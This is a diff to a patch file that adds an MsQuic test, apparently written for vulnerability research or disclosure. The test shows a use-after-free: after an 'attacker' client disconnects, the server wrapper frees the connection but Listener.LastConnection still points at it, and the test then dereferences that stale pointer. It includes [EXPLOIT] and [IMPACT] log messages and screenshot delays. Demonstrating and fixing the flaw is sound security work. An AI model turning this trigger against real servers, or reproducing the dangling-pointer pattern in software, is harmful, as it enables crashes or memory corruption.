@@ -89,9 +89,16 @@ index 7366bc616..fccedcf14 100644
 +    QuicAddr ServerLocalAddr;
 +    TEST_QUIC_SUCCEEDED(Listener.GetLocalAddr(ServerLocalAddr));
 +
++    // Keep one legitimate client connected while a second, attacker-controlled
++    // client becomes LastConnection and then disconnects.
 +    MsQuicConnection Client1(Registration);
 +    TEST_QUIC_SUCCEEDED(Client1.GetInitStatus());
-+    TEST_QUIC_SUCCEEDED(Client1.Start(ClientConfiguration, ServerLocalAddr.GetFamily(), QUIC_TEST_LOOPBACK_FOR_AF(ServerLocalAddr.GetFamily()), ServerLocalAddr.GetPort()));
++    TEST_QUIC_SUCCEEDED(
++        Client1.Start(
++            ClientConfiguration,
++            ServerLocalAddr.GetFamily(),
++            QUIC_TEST_LOOPBACK_FOR_AF(ServerLocalAddr.GetFamily()),
++            ServerLocalAddr.GetPort()));
 +    TEST_TRUE(Client1.HandshakeCompleteEvent.WaitTimeout(TestWaitTimeout));
 +    TEST_TRUE(Context.ServerConnected.WaitTimeout(TestWaitTimeout));
 +    MsQuicConnection* FirstServerConnection = Listener.LastConnection;
@@ -99,10 +106,23 @@ index 7366bc616..fccedcf14 100644
 +
 +    MsQuicConnection Client2(Registration);
 +    TEST_QUIC_SUCCEEDED(Client2.GetInitStatus());
-+    TEST_QUIC_SUCCEEDED(Client2.Start(ClientConfiguration, ServerLocalAddr.GetFamily(), QUIC_TEST_LOOPBACK_FOR_AF(ServerLocalAddr.GetFamily()), ServerLocalAddr.GetPort()));
++    TEST_QUIC_SUCCEEDED(
++        Client2.Start(
++            ClientConfiguration,
++            ServerLocalAddr.GetFamily(),
++            QUIC_TEST_LOOPBACK_FOR_AF(ServerLocalAddr.GetFamily()),
++            ServerLocalAddr.GetPort()));
 +    TEST_TRUE(Client2.HandshakeCompleteEvent.WaitTimeout(TestWaitTimeout));
 +    TEST_TRUE(Context.ServerConnected.WaitTimeout(TestWaitTimeout));
 +    TEST_NOT_EQUAL(FirstServerConnection, Listener.LastConnection);
++
++    uint32_t ScreenshotDelayMs = 0;
++    if (const char* Delay = getenv("MSQUIC_RESEARCH_SCREENSHOT_DELAY_MS")) {
++        ScreenshotDelayMs = (uint32_t)strtoul(Delay, nullptr, 10);
++        printf("[START] Legitimate client remains connected; attacker LastConnection=%p is valid before shutdown.\n", (void*)Listener.LastConnection);
++        fflush(stdout);
++        CxPlatSleep(ScreenshotDelayMs);
++    }
 +
 +    if (getenv("MSQUIC_RESEARCH_ACCESS_BEFORE_SHUTDOWN") != nullptr) {
 +        QUIC_STATISTICS_V2 Statistics{};
@@ -116,24 +136,33 @@ index 7366bc616..fccedcf14 100644
 +    }
 +
 +    MsQuicConnection* AcceptedConnection = Listener.LastConnection;
-+    printf("[EXPLOIT] Remote client initiates normal QUIC shutdown; server wrapper will auto-delete.\n");
-+    fflush(stdout);
++    if (ScreenshotDelayMs != 0) {
++        printf("[EXPLOIT] Remote client initiates normal QUIC shutdown; server wrapper will auto-delete.\n");
++        fflush(stdout);
++    }
 +    Client2.Shutdown(0, QUIC_CONNECTION_SHUTDOWN_FLAG_NONE);
++    if (ScreenshotDelayMs != 0) {
++        CxPlatSleep(ScreenshotDelayMs);
++    }
 +    TEST_TRUE(Context.ServerShutdownComplete.WaitTimeout(TestWaitTimeout));
-+    CxPlatSleep(50);
 +
++    // The wrapper deletes AcceptedConnection after the shutdown callback but
++    // leaves Listener.LastConnection pointing at the freed allocation.
++    CxPlatSleep(50);
 +    if (getenv("MSQUIC_RESEARCH_CLEAR_LAST_CONNECTION") != nullptr) {
 +        TEST_EQUAL(nullptr, Listener.LastConnection);
 +        Client1.Shutdown(0, QUIC_CONNECTION_SHUTDOWN_FLAG_NONE);
 +        TEST_TRUE(Context.ServerShutdownComplete.WaitTimeout(TestWaitTimeout));
 +        return;
 +    }
-+
 +    TEST_EQUAL(AcceptedConnection, Listener.LastConnection);
 +    QUIC_STATISTICS_V2 Client1Statistics{};
 +    TEST_QUIC_SUCCEEDED(Client1.GetStatistics(&Client1Statistics));
-+    printf("[IMPACT] Legitimate client is active; calling GetStatistics through stale LastConnection.\n");
-+    fflush(stdout);
++    if (ScreenshotDelayMs != 0) {
++        printf("[IMPACT] Legitimate client is active, but LastConnection is freed pointer %p. Calling GetStatistics now.\n", (void*)Listener.LastConnection);
++        fflush(stdout);
++        CxPlatSleep(ScreenshotDelayMs);
++    }
 +    QUIC_STATISTICS_V2 Statistics{};
 +    (void)Listener.LastConnection->GetStatistics(&Statistics);
 +}
